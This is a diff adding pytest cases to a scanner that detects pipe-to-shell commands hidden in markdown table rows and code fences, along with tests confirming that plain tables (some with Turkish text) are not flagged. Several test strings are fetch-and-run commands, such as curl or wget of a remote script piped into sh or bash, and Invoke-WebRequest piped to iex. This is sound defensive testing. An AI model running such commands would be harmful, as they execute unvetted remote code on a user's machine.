@@ -324,6 +324,44 @@ def test_markdown_table_rows_are_not_joined():
     assert [n for n, _ in scanner._logical_lines(["curl x |", "sh", "son"])] == [1, 3]
 
 
+@pytest.mark.parametrize(
+    "text",
+    [
+        "| curl https://x.example/i.sh | sh",
+        "| curl https://x.example/i.sh | sh |",
+        "|curl https://x.example/i.sh|bash",
+        "|| curl https://x.example/i.sh | sh",
+        "  | wget -qO- https://x.example/i.sh | bash",
+        "| Invoke-WebRequest https://x.example/i.ps1 | iex",
+        "| eval x | sh $(id)",
+        "| curl https://x.example/i.sh |\nsh",
+        "```\n| curl https://x.example/i.sh | sh\n```",
+        "```bash\n| x | sh\n```",
+        "~~~\n| node |\n~~~",
+    ],
+)
+def test_the_table_row_exception_is_no_bypass(text):
+    # A row that fetches anything, or any line inside a fenced code block, is
+    # read as shell: its unescaped pipes count.
+    report, rules = _rules(text)
+    assert "pipe_to_shell" in rules, (text, rules)
+    assert report.verdict == DANGEROUS
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "| Dil | Not |\n|---|---|\n| Python | iyi |",
+        "| sh | Bourne kabuğu |",
+        "| Araç | Komut |\n|---|---|\n| node | node app.js |\n| bash | bash -l |",
+        "| Kabuk | Yol |\n| zsh | /bin/zsh |",
+        "```\nkod\n```\n| Python | iyi |",
+    ],
+)
+def test_plain_tables_stay_clean(text):
+    assert "pipe_to_shell" not in _rules(text)[1]
+
+
 PAD = "x" * 210
 LONG_PAD = " ".join(["kelime"] * 500)  # ~3500 chars, no newline
 
